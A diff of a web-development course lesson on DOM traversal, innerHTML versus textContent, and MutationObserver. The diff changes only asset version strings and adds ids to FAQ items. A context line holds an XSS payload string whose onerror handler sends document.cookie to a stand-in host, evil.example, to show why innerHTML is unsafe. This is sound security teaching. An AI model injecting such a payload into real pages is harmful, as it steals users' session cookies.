@@ -1,6 +1,6 @@
 <!doctype html>
 <html lang="en"><head><meta charset="utf-8"><meta name="robots" content="noindex"><meta name="viewport" content="width=device-width,initial-scale=1">
-<title>14 · DOM traversal, manipulation and MutationObserver</title><link rel="stylesheet" href="../assets/style.css?v=4e7b81d7"><script src="../assets/theme.js?v=4e7b81d7"></script></head>
+<title>14 · DOM traversal, manipulation and MutationObserver</title><link rel="stylesheet" href="../assets/style.css?v=615b06d1"><script src="../assets/theme.js?v=615b06d1"></script></head>
 <body><main class="wide">
 <p class="kicker"><span class="crumbs"><a href="../reference/syllabus.html">Course map</a> · <a href="../reference/syllabus.html#browser-and-platform">Part 2: Browser and platform</a> · Lesson 14</span><!--/crumbs--> · topics d1 (traversal and manipulation), d2 (MutationObserver), d9 (detecting added elements)</p>
 <h1>DOM traversal, manipulation and MutationObserver</h1>
@@ -106,12 +106,12 @@ button.closest('button') === button;  // true: it starts with itself</code></pre
 <tr><td><code>querySelectorAll</code></td><td><code>NodeList</code></td><td>No</td><td>You will loop and maybe mutate</td></tr>
 <tr><td><code>getElementsByClassName</code> / <code>TagName</code></td><td><code>HTMLCollection</code></td><td>Yes</td><td>You want it to track changes</td></tr>
 </table>
-<details class="ask"><summary>An attribute and a property: what is the difference?</summary><p>The attribute is what is written in the markup (<code>getAttribute</code>); the property is the current value on the JavaScript object. For many they mirror each other; for an input they do not: after the user types, or after <code>input.value = 'b'</code>, the property is <code>b</code> and <code>getAttribute('value')</code> is still the original. That is also why a <code>MutationObserver</code> cannot see typing.</p></details>
+<details class="ask" id="q-e59c71a1"><summary>An attribute and a property: what is the difference?</summary><p>The attribute is what is written in the markup (<code>getAttribute</code>); the property is the current value on the JavaScript object. For many they mirror each other; for an input they do not: after the user types, or after <code>input.value = 'b'</code>, the property is <code>b</code> and <code>getAttribute('value')</code> is still the original. That is also why a <code>MutationObserver</code> cannot see typing.</p></details>
 <details class="ask example"><summary>attribute and property drift apart</summary><pre><code>// &lt;input id="i" value="a"&gt;
 i.value = 'b';
 i.value;                   // "b": property, the current value
 i.getAttribute('value');   // "a": attribute, what the markup says</code></pre></details>
-<details class="ask"><summary><code>closest</code> or a loop over <code>parentElement</code>?</summary><code>closest</code> for any selector test: it includes the element itself and reads clearly. A loop only when the condition is not expressible as a selector, or when you must climb out of shadow trees (go to <code>getRootNode().host</code>, see <a href="0048-shadow-dom-forms-native-overrides.html#shadow">lesson <span data-ln="0048">15</span></a>).</details>
+<details class="ask" id="q-517428ad"><summary><code>closest</code> or a loop over <code>parentElement</code>?</summary><code>closest</code> for any selector test: it includes the element itself and reads clearly. A loop only when the condition is not expressible as a selector, or when you must climb out of shadow trees (go to <code>getRootNode().host</code>, see <a href="0048-shadow-dom-forms-native-overrides.html#shadow">lesson <span data-ln="0048">15</span></a>).</details>
 <h2 id="tiers"><span class="secno">4. </span>Code, from trivial to advanced</h2>
 <h3><span class="tier t1">Trivial</span>Find, climb, verify</h3>
 <pre><code>const _field = document.querySelector&lt;HTMLInputElement&gt;('input[autocomplete="cc-number"]');
@@ -155,7 +155,7 @@ _card.querySelector('strong')!.textContent = userSuppliedTitle;       // data go
 listB.append(item);
 listA.contains(item);              // false: moved, not copied
 listB.lastElementChild === item;   // true</code></pre></details>
-<details class="ask"><summary>Is one insertion with a <code>DocumentFragment</code> much faster than many appends?</summary><p>Usually only modestly: the browser does not lay out between appends unless you read geometry (<a href="0010-rendering-pipeline.html#tiers">lesson <span data-ln="0010">11</span></a>). The clear wins are fewer mutation records, no half-built list being observed, and tidy code. Measure before claiming a speed-up.</p></details>
+<details class="ask" id="q-0bbcaad4"><summary>Is one insertion with a <code>DocumentFragment</code> much faster than many appends?</summary><p>Usually only modestly: the browser does not lay out between appends unless you read geometry (<a href="0010-rendering-pipeline.html#tiers">lesson <span data-ln="0010">11</span></a>). The clear wins are fewer mutation records, no half-built list being observed, and tidy code. Measure before claiming a speed-up.</p></details>
 <h3 id="xss"><span class="tier t2">Intermediate</span><code>textContent</code> vs <code>innerHTML</code></h3>
 <p class="note"><strong>Reminder:</strong> <strong>sanitise</strong> means remove the dangerous parts of HTML and keep the rest; <strong>CSP</strong> and Trusted Types are browser-enforced limits on what may run (covered later in <a href="0013-frontend-security.html#csp">lesson <span data-ln="0013">18</span></a>).</p>
 <pre><code>const _name = '&lt;img src=x onerror="fetch(\'//evil.example?c=\' + document.cookie)"&gt;';
@@ -164,7 +164,7 @@ el.innerHTML = _name;     // XSS: the handler runs (inserted &lt;script&gt; tags
 el.textContent = _name;   // safe: renders the characters</code></pre>
 <p>In an extension this is worse than on your own site: page text is attacker-controlled input, and your script may hold privileges the page does not. Never interpolate scraped text into markup. If you must render HTML, sanitise it; pages with a Trusted Types CSP reject raw strings at these sinks (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Trusted_Types_API">MDN: Trusted Types</a>, <a href="0013-frontend-security.html">lesson <span data-ln="0013">18</span></a>). Note also that <code>innerHTML +=</code> re-parses the whole element, destroying the page's listeners and input state.</p>
 
-<details class="ask"><summary><code>textContent</code> or <code>innerText</code>?</summary><code>textContent</code> returns every text node, including hidden ones and the contents of <code>script</code>. <code>innerText</code> returns roughly what is rendered, so it needs up-to-date layout and can force it (<a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLElement/innerText">MDN: innerText</a>). Default to <code>textContent</code>.</details>
+<details class="ask" id="q-feaadb31"><summary><code>textContent</code> or <code>innerText</code>?</summary><code>textContent</code> returns every text node, including hidden ones and the contents of <code>script</code>. <code>innerText</code> returns roughly what is rendered, so it needs up-to-date layout and can force it (<a href="https://developer.mozilla.org/en-US/docs/Web/API/HTMLElement/innerText">MDN: innerText</a>). Default to <code>textContent</code>.</details>
 <details class="ask example"><summary>hidden text</summary><pre><code>// &lt;div id="d"&gt;Pay &lt;span style="display: none"&gt;secret&lt;/span&gt; now&lt;/div&gt;
 d.textContent;   // "Pay secret now"
 d.innerText;     // "Pay now"</code></pre></details>
@@ -216,7 +216,7 @@ _observer.observe(document.documentElement, { childList: true, subtree: true });
 // later: const pending = _observer.takeRecords(); _observer.disconnect();</code></pre>
 <p>Observe <code>document.documentElement</code> rather than <code>body</code>: a script running at <code>document_start</code> may have no <code>body</code> yet, and some apps replace <code>body</code> wholesale.</p>
 
-<details class="ask"><summary>Why did browsers replace Mutation Events?</summary><p>The old events (<code>DOMNodeInserted</code> and friends) fired synchronously in the middle of the mutation, once per change, and bubbled. They were slow and re-entrant. Observers batch records and deliver them afterwards. Mutation Events have been removed from current Chrome (<a href="https://developer.chrome.com/blog/mutation-events-deprecation">Chrome: deprecation</a>).</p></details>
+<details class="ask" id="q-9962b0c9"><summary>Why did browsers replace Mutation Events?</summary><p>The old events (<code>DOMNodeInserted</code> and friends) fired synchronously in the middle of the mutation, once per change, and bubbled. They were slow and re-entrant. Observers batch records and deliver them afterwards. Mutation Events have been removed from current Chrome (<a href="https://developer.chrome.com/blog/mutation-events-deprecation">Chrome: deprecation</a>).</p></details>
 <div class="demo-box">
 <p>Press the buttons and watch the batched records.</p>
 <p><button type="button" id="mo-add">Append 3 rows</button> <button type="button" id="mo-attr">Toggle attribute</button> <button type="button" id="mo-input">Set input.value</button></p>
@@ -259,7 +259,7 @@ function watch(selector: string, onFound: (el: Element) =&gt; void, signal: Abor
 <tr><td>4</td><td><code>div.querySelectorAll('form.pay')</code></td><td>Yes: <code>onFound</code> runs once</td></tr>
 <tr><td>5</td><td>The framework later moves the <code>div</code>: it appears in <code>addedNodes</code> again</td><td><code>_seen</code> blocks a second call</td></tr>
 </table>
-<details class="ask"><summary>Why observe first and scan second?</summary><p>If you scan first, an element inserted between the scan and <code>observe()</code> could be missed in code with an <code>await</code> in between. Observing first can only find something twice, and <code>_seen</code> makes that harmless.</p></details>
+<details class="ask" id="q-20165028"><summary>Why observe first and scan second?</summary><p>If you scan first, an element inserted between the scan and <code>observe()</code> could be missed in code with an <code>await</code> in between. Observing first can only find something twice, and <code>_seen</code> makes that harmless.</p></details>
 <h3 id="wait"><span class="tier t3">Advanced</span><code>waitForElement</code> with AbortSignal</h3>
 <p class="note"><strong>Reminder:</strong> a <strong>promise</strong> is a value that arrives later and <code>await</code> pauses the function until it does (<a href="0002-promises-async-await.html#model">lesson <span data-ln="0002">8</span></a>).</p>
 <details class="ask example"><summary>using it</summary><pre><code>const button = await waitForElement('#pay', { signal: AbortSignal.timeout(5000) });
@@ -290,7 +290,7 @@ button.focus();   // runs once #pay exists; after 5 s without it, the await thro
 const _pay = await waitForElement&lt;HTMLButtonElement&gt;('#pay', { signal: AbortSignal.timeout(10_000) });</code></pre>
 <p>Never ship it without a way out: an element that never appears leaves a live observer and a pending promise. <a href="https://developer.mozilla.org/en-US/docs/Web/API/AbortSignal/timeout_static"><code>AbortSignal.timeout()</code></a> covers the deadline; <a href="https://developer.mozilla.org/en-US/docs/Web/API/AbortSignal/any_static"><code>AbortSignal.any()</code></a> combines it with your teardown signal.</p>
 
-<details class="ask"><summary>Why does <code>waitForElement</code> observe <code>attributes</code> too?</summary><p>Because a selector can start to match without any insertion: a class is added or <code>hidden</code> is removed. Without <code>attributes: true</code> the promise would hang.</p></details>
+<details class="ask" id="q-159ebc39"><summary>Why does <code>waitForElement</code> observe <code>attributes</code> too?</summary><p>Because a selector can start to match without any insertion: a class is added or <code>hidden</code> is removed. Without <code>attributes: true</code> the promise would hang.</p></details>
 <h3 id="loop"><span class="tier t3">Advanced</span>Do not trigger yourself; batch on busy pages</h3>
 <div class="plain"><p>If your callback changes the page it watches, the change creates a new record, which calls the callback again. Each round is a microtask, and microtasks run before the browser can paint or handle input, so an endless round freezes the tab.</p></div>
 <pre><code>const _pending = new Set&lt;Element&gt;();
@@ -520,7 +520,7 @@ console.log(live.length, snapshot.length, nodes.length);</code></pre>
   });
 })();
 </script>
-<script src="../assets/quiz.js?v=4e7b81d7"></script>
-<script src="../assets/predict.js?v=4e7b81d7"></script>
-<script src="../assets/nav.js?v=4e7b81d7"></script>
+<script src="../assets/quiz.js?v=615b06d1"></script>
+<script src="../assets/predict.js?v=615b06d1"></script>
+<script src="../assets/nav.js?v=615b06d1"></script>
 </main></body></html>
